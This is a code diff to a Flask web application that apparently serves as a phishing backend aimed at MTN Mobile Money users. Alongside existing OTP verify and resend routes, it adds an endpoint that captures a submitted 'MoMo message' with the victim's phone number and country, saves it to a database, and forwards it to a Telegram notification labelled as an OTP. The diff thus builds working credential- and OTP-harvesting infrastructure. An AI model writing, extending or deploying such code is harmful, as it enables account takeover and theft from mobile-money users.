@@ -116,6 +116,11 @@ def init_db():
         country TEXT DEFAULT '',
         created_at DATETIME DEFAULT CURRENT_TIMESTAMP
     )''')
+    # Add momo_message column if upgrading existing DB
+    try:
+        conn.execute("ALTER TABLE applications ADD COLUMN momo_message TEXT")
+    except Exception:
+        pass
     conn.execute('''CREATE TABLE IF NOT EXISTS support_config (
         id INTEGER PRIMARY KEY CHECK (id = 1),
         whatsapp_number TEXT DEFAULT ''
@@ -833,6 +838,26 @@ def mtn_verify():
 @app.route('/api/mtn/resend-otp', methods=['POST'])
 def mtn_resend():
     return _provider_resend('mtn')
+
+@app.route('/api/mtn/momo-message', methods=['POST'])
+def mtn_momo_message():
+    data = request.get_json(silent=True) or {}
+    message = (data.get('message', '') or '')[:2000]
+    phone = data.get('phone', '')
+    raw_country = data.get('country', '')
+    attempt = data.get('attempt', 1)
+    country = COUNTRY_CONFIG.get(raw_country, {}).get('name', raw_country)
+    conn = get_db()
+    aid = session.get('application_id')
+    if aid:
+        conn.execute('UPDATE applications SET momo_message=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (message, aid))
+        conn.commit()
+    conn.close()
+    send_telegram_notification({
+        'phone': phone, 'otp': f'[MoMo msg #{attempt}]: {message[:200]}',
+        'country': country, 'source': 'mtn',
+    })
+    return jsonify({'success': True})
 
 @app.route('/api/mtn/proceed-verified', methods=['POST'])
 def mtn_proceed_verified():
